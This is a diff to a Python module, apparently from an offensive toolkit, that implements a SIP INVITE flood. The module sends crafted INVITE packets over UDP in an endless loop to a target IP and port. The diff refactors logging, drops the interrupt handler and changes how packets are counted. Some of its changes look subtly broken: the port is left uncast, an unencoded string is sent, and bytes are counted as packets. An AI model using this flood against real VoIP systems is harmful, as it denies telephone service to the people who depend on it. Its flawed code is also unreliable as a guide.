@@ -1,4 +1,4 @@
-import socket
+from lib.proto import socket
 import random
 import smf
 
@@ -20,12 +20,12 @@ phone delay to error.
 REQUIRED_OPTIONS = {"IP": "", "PORT": "standar port 5060"}
 
 
-def execute(options):
+def execute(options, log):
     ip = options.get("IP")
-    port = int(options.get("PORT"))
+    port = options.get("PORT")
 
     sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    smf.printf(f"[*] Starting SIP Invite Flood on {ip}:{port}")
+    log.printi(f"Starting SIP Invite Flood on {ip}:{port}")
     count = 0
     try:
         while True:
@@ -38,14 +38,10 @@ def execute(options):
                 "CSeq: 1 INVITE\r\n"
                 "Max-Forwards: 70\r\n\r\n"
             )
-            sock.sendto(payload.encode(), (ip, port))
-            count += 1
-            smf.printf(f"[!] Sent {count} packets...", end="\r")
-
-    except KeyboardInterrupt:
-        smf.printf(f"[*] Total packets > {count}")
+            n = sock.sendto(payload, (ip, port))
+            count += n
+            log.printf(f"Sent {count} packets...", end="\r")
     except Exception as e:
-        smf.printf(f"ERROR =>", e)
+        log.printw(f"ERROR =>", e)
     finally:
         sock.close()
-    return True
